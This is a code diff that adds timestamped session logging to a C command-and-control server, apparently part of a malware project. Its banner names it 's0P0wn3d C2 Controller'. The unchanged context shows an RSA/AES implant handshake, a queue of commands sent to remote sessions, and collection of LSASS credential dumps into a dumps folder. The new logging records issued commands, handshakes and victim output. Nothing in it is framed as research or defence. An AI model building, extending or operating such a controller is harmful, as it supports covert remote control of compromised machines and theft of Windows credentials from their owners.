@@ -23,6 +23,7 @@
 #include <stdio.h>
 #include <stdlib.h>
 #include <string.h>
+#include <stdarg.h>
 #include <time.h>
 #include <sys/stat.h>
 
@@ -63,6 +64,48 @@ static int           session_key_set[MAX_SESSIONS];
 
 #define DUMP_FILE_PREFIX "dumps/lsass_"
 #define DUMP_FILE_SUFFIX ".bin"
+
+/* ── Session log ──────────────────────────────────────────────────── */
+
+static FILE *g_logfile = NULL;
+
+static void log_open(void)
+{
+#ifdef _WIN32
+    _mkdir("logs");
+#else
+    mkdir("logs", 0755);
+#endif
+    char filename[256];
+    time_t now = time(NULL);
+    struct tm *t = localtime(&now);
+    snprintf(filename, sizeof(filename),
+             "logs/session_%04d%02d%02d_%02d%02d%02d.log",
+             t->tm_year + 1900, t->tm_mon + 1, t->tm_mday,
+             t->tm_hour, t->tm_min, t->tm_sec);
+    g_logfile = fopen(filename, "w");
+    if (g_logfile)
+        printf("[controller] logging to %s\n", filename);
+}
+
+static void log_write(const char *fmt, ...)
+{
+    if (!g_logfile) return;
+    time_t now = time(NULL);
+    struct tm *t = localtime(&now);
+    fprintf(g_logfile, "[%02d:%02d:%02d] ",
+            t->tm_hour, t->tm_min, t->tm_sec);
+    va_list ap;
+    va_start(ap, fmt);
+    vfprintf(g_logfile, fmt, ap);
+    va_end(ap);
+    fflush(g_logfile);
+}
+
+static void log_close(void)
+{
+    if (g_logfile) { fclose(g_logfile); g_logfile = NULL; }
+}
 
 static int save_dump(const unsigned char *data, size_t data_len,
                      const char *session_id)
@@ -164,6 +207,7 @@ static void queue_command(const char *cmd, const char *args, int seq)
     cmd_queue[cmd_head].seq = seq;
     cmd_head = (cmd_head + 1) % CMD_QUEUE_SIZE;
     cmd_count++;
+    log_write("CMD> %s %s (seq %d)\n", cmd, args ? args : "", seq);
 }
 
 static int dequeue_command(queued_cmd_t *out)
@@ -227,6 +271,7 @@ static void handle_request(int client_fd, const char *client_addr)
     if (strcmp(req.method, "GET") == 0 && strcmp(req.path, EP_KEY) == 0) {
         snprintf(response_body, sizeof(response_body), "%s", g_crypto.pub_pem_b64);
         printf("[controller] %s -> GET /key\n", client_addr);
+        log_write("HANDSHAKE> %s requested RSA public key\n", client_addr);
 
     /* ── POST /handshake ───────────────────────────────────────────── */
     } else if (strcmp(req.method, "POST") == 0 && strcmp(req.path, EP_HANDSHAKE) == 0) {
@@ -251,6 +296,7 @@ static void handle_request(int client_fd, const char *client_addr)
             } else {
                 int idx = store_session_key("pending", session_key, session_key_len);
                 printf("[controller] %s -> POST /handshake (key idx=%d)\n", client_addr, idx);
+                log_write("HANDSHAKE> %s session key established (idx=%d)\n", client_addr, idx);
                 snprintf(response_body, sizeof(response_body), "{\"status\":\"ok\"}");
             }
         }
@@ -328,6 +374,8 @@ static void handle_request(int client_fd, const char *client_addr)
 
                 session_touch(session);
                 session_record(session, "(result)", output, seq);
+
+                log_write("OUT< [session: %s, seq: %d]\n%s\n", session, seq, output);
 
                 printf("[controller] %s -> POST /result [session: %s, seq: %d]\n",
                        client_addr, session, seq);
@@ -527,12 +575,15 @@ int main(void)
     pthread_detach(srv_thread);
 #endif
 
+    log_open();
+
     printf("+==========================================================+\n");
     printf("|   s0P0wn3d C2 Controller -- M5 (Extended)                |\n");
     printf("+==========================================================+\n");
     printf("[controller] listening on 0.0.0.0:%d\n", C2_PORT);
     printf("[controller] crypto: RSA-2048-OAEP + AES-256-CBC\n");
     printf("[controller] creds:  LSASS dump -> dumps/lsass_*.bin\n");
+    printf("[controller] logs:   logs/session_*.log (auto)\n");
     printf("[controller] type 'help' for commands\n\n");
 
     char line[MAX_CMD_LEN + MAX_ARGS_LEN];
@@ -704,6 +755,7 @@ int main(void)
     close(server_fd);
 #endif
 
+    log_close();
     printf("[controller] shutting down.\n");
     return 0;
 }
